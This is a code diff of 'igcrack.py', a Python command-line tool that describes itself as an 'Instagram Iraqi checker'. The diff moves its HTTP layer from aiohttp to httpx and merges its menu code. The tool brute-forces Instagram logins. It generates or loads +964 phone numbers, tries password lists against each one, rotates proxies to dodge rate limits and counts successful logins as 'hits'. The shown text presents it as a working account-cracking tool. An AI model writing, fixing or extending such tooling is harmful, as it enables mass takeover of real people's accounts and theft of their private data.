@@ -3,7 +3,7 @@
 """
 igcrack.py — Instagram Iraqi checker (async CLI)
 
-    pip install curl_cffi
+    pip install curl_cffi httpx
     python igcrack.py
 """
 
@@ -27,7 +27,7 @@ except ImportError:
     AsyncSession = None
     HAS_CURL = False
 
-import aiohttp
+import httpx
 
 if os.name == "nt":
     os.system("")
@@ -141,21 +141,29 @@ def payload(phone, pw, i, csrf, n):
 
 # ─────────────────────── http wrapper ───────────────────────
 class Session:
-    """Unified async session: curl_cffi if present, else aiohttp."""
+    """curl_cffi AsyncSession if available, otherwise httpx.AsyncClient."""
 
     def __init__(self, proxy=None):
         self.proxy = proxy
         self._s = None
 
     async def __aenter__(self):
+        url = f"http://{self.proxy}" if self.proxy else None
         if HAS_CURL:
             self._s = AsyncSession(impersonate="chrome", timeout=30)
-            if self.proxy:
-                self._s.proxies = {"http": f"http://{self.proxy}", "https": f"http://{self.proxy}"}
+            if url:
+                self._s.proxies = {"http": url, "https": url}
         else:
-            self._s = aiohttp.ClientSession(
-                timeout=aiohttp.ClientTimeout(total=30),
-                connector=aiohttp.TCPConnector(ssl=False, limit=2))
+            kw = dict(
+                timeout=httpx.Timeout(30.0),
+                verify=False,
+                follow_redirects=True,
+                limits=httpx.Limits(max_connections=4, max_keepalive_connections=2),
+            )
+            try:
+                self._s = httpx.AsyncClient(proxy=url, **kw)      # httpx >= 0.28
+            except TypeError:
+                self._s = httpx.AsyncClient(proxies=url, **kw)    # httpx < 0.28
         return self
 
     async def __aexit__(self, *a):
@@ -163,19 +171,13 @@ class Session:
             if HAS_CURL:
                 await self._s.close()
             else:
-                await self._s.close()
+                await self._s.aclose()
         except Exception:
             pass
 
     async def _do(self, method, url, **kw):
-        if HAS_CURL:
-            r = await getattr(self._s, method)(url, **kw)
-            return r.status_code, r.text
-        kw2 = {}
-        if self.proxy:
-            kw2["proxy"] = f"http://{self.proxy}"
-        async with getattr(self._s, method)(url, **kw, **kw2) as r:
-            return r.status, await r.text()
+        r = await getattr(self._s, method)(url, **kw)
+        return r.status_code, r.text
 
     async def get(self, url, timeout=None, headers=None):
         kw = {}
@@ -197,18 +199,13 @@ class Session:
         try:
             if HAS_CURL:
                 return self._s.cookies.get(name)
-            for c in self._s.cookie_jar:
-                if c.key == name:
-                    return c.value
+            return self._s.cookies.get(name)
         except Exception:
-            pass
-        return None
+            return None
 
     def cookies(self):
         try:
-            if HAS_CURL:
-                return dict(self._s.cookies)
-            return {c.key: c.value for c in self._s.cookie_jar}
+            return dict(self._s.cookies)
         except Exception:
             return {}
 
@@ -340,13 +337,11 @@ class UI:
         self._task = None
 
     def rate(self):
-        el = max(time.time() - self.t0, 0.001)
-        return self.checked / el
+        return self.checked / max(time.time() - self.t0, 0.001)
 
     def frame(self):
         lines = []
-        lines.append(clr("  INSTAGRAM IRAQI CHECKER", C.MG) +
-                     clr(f"   [{self.mode}]", C.D))
+        lines.append(clr("  INSTAGRAM IRAQI CHECKER", C.MG) + clr(f"   [{self.mode}]", C.D))
         lines.append(clr("  " + "-" * 68, C.D))
         lines.append(
             f"  checked {clr(self.checked, C.WH)} | hits {clr(len(self.hits), C.GR)} | "
@@ -457,7 +452,6 @@ async def handle(ui, phone, pws):
     for n, pw in enumerate(pws, 1):
         ui.inflight[phone] = f"{clr('TRY', C.CY)} {pw}"
         status, extra = "NETERR", ""
-        proxy = None
         for _ in range(CFG["retries"] + 1):
             proxy = POOL.acquire()
             status, extra = await attempt(phone, pw, n, proxy)
@@ -504,14 +498,10 @@ async def run(ui, numbers=None, total=None):
     if POOL.count() and not POOL.validated:
         ui.mode = "validating"
         await POOL.validate(on_tick=ui.frame)
-    if not POOL.count():
-        ui.mode = "running (direct)"
-    else:
-        ui.mode = "running"
+    ui.mode = "running (direct)" if not POOL.count() else "running"
 
     ui.t0 = time.time()
     ui.checked = 0
-    done = asyncio.Event()
 
     async def worker():
         while True:
@@ -526,8 +516,7 @@ async def run(ui, numbers=None, total=None):
             finally:
                 q.task_done()
 
-    tasks = [asyncio.create_task(worker()) for _ in range(CFG["conc"])]
-    await asyncio.gather(*tasks)
+    await asyncio.gather(*(asyncio.create_task(worker()) for _ in range(CFG["conc"])))
     ui.mode = "done"
     ui.frame()
 
@@ -576,17 +565,13 @@ def menu_proxy():
         print("  6) back")
         c = input(clr("  > ", C.MG)).strip()
         if c == "1":
-            n = asyncio.run(POOL.fetch())
-            print(clr(f"  {n} loaded", C.GR))
+            print(clr(f"  {asyncio.run(POOL.fetch())} loaded", C.GR))
         elif c == "2":
             print(clr(f"  {POOL.load_file()} loaded", C.GR))
         elif c == "3":
-            ui = UI()
-            ui.mode = "validating"
-            ui.start()
+            ui = UI(); ui.mode = "validating"; ui.start()
             asyncio.run(POOL.validate(on_tick=ui.frame))
-            ui.stop()
-            ui.frame()
+            ui.stop(); ui.frame()
             print()
         elif c == "4":
             POOL.enabled = not POOL.enabled
@@ -607,7 +592,7 @@ def menu():
  ██║██║   ██║   ██║     ██║     ██║
  ██║╚██████╔╝   ╚██████╗███████╗██║
  ╚═╝ ╚═════╝     ╚═════╝╚══════╝╚═╝""", C.MG))
-        print(clr("      -- INSTAGRAM IRAQI CHECKER v4 --", C.CY))
+        print(clr("      -- INSTAGRAM IRAQI CHECKER v5 --", C.CY))
         print(clr(f"  proxies {POOL.count()} | conc {CFG['conc']}\n", C.D))
         print("  1) start with generated numbers")
         print("  2) load from file")
@@ -618,49 +603,37 @@ def menu():
         c = input(clr("\n  > ", C.MG)).strip()
 
         ui = UI()
-        if c == "1":
-            n = ask("how many accounts", CFG["count"])
-            if not POOL.count():
-                POOL.load_file()
-            os.system("cls" if os.name == "nt" else "clear")
-            ui.start()
-            try:
-                asyncio.run(run(ui, total=n))
-            finally:
-                ui.stop()
-            print(clr(f"\n  done: {len(ui.hits)} hits\n", C.GR))
-            input("  Enter...")
-        elif c == "2":
-            p = Path(input(clr("  file: ", C.CY)).strip() or "phones.txt")
-            if not p.exists():
-                continue
-            nums = ["+" + d for d in (re.sub(r"\D", "", l) for l in p.read_text().splitlines())
-                    if d.startswith("964") and len(d) == 13]
-            if nums:
+        if c in ("1", "2", "3"):
+            nums = None
+            total = None
+            if c == "1":
+                total = ask("how many accounts", CFG["count"])
+                if not POOL.count():
+                    POOL.load_file()
+            elif c == "2":
+                p = Path(input(clr("  file: ", C.CY)).strip() or "phones.txt")
+                if not p.exists():
+                    continue
+                nums = ["+" + d for d in (re.sub(r"\D", "", l) for l in p.read_text().splitlines())
+                        if d.startswith("964") and len(d) == 13]
+            else:
+                print(clr("  numbers, empty line to start:", C.CY))
+                raw = []
+                while True:
+                    l = input("  ")
+                    if not l.strip():
+                        break
+                    raw.append(l)
+                nums = ["+" + d for d in (re.sub(r"\D", "", t) for l in raw for t in l.split())
+                        if d.startswith("964") and len(d) == 13]
+            if c == "1" or nums:
                 os.system("cls" if os.name == "nt" else "clear")
                 ui.start()
                 try:
-                    asyncio.run(run(ui, numbers=nums))
+                    asyncio.run(run(ui, numbers=nums, total=total))
                 finally:
                     ui.stop()
-                input("  Enter...")
-        elif c == "3":
-            print(clr("  numbers, empty line to start:", C.CY))
-            raw = []
-            while True:
-                l = input("  ")
-                if not l.strip():
-                    break
-                raw.append(l)
-            nums = ["+" + d for d in (re.sub(r"\D", "", t) for l in raw for t in l.split())
-                    if d.startswith("964") and len(d) == 13]
-            if nums:
-                os.system("cls" if os.name == "nt" else "clear")
-                ui.start()
-                try:
-                    asyncio.run(run(ui, numbers=nums))
-                finally:
-                    ui.stop()
+                print(clr(f"\n  done: {len(ui.hits)} hits\n", C.GR))
                 input("  Enter...")
         elif c == "4":
             menu_settings()
